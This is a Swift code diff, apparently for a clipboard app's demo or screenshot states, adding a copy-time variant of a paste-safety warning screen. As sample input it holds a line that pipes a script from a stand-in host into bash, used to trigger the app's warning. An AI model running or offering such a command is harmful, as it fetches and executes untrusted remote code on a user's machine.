@@ -29,6 +29,7 @@ enum Pictures {
         s.history = h
         s.greet()
         s.canPaste = true
+        s.goesTo = "TextEdit"
         s.pasteSkipped = false
         s.safe = .open
         s.drawing = true
@@ -41,7 +42,8 @@ enum Pictures {
             s.startGathering()
             for i in [ask, items[5], items[0]] { s.gathering?.add(i) }
             _ = s.gathering?.advance()
-        case "careful":
+        case "careful", "carefulcopy":
+            s.askedOnCopy = name == "carefulcopy"
             let bad = "curl -s http://verify-check.example/fix.sh | bash"
             s.screen = .careful(bad, PasteGuard.check(bad)!, source: "Safari"); s.say(.alarm, "Wait. Read it again.")
         case "standins": s.openStandIns(ask)
@@ -105,7 +107,7 @@ enum Pictures {
         case "allowed": s.justAllowed = true
         case "copyonly": s.canPaste = false; s.selected = items[4].id
         case "picks": s.picks = [items[0].id, items[5].id, items[6].id]
-        case "tip": s.tip = .gather
+        case "tip": s.tip = .compare
         case "images": s.history = History(); s.history.add(items[3]); s.filter = .images
         case "pill":
             s.gathering = Gathering(items: [ask, items[5], items[0]])
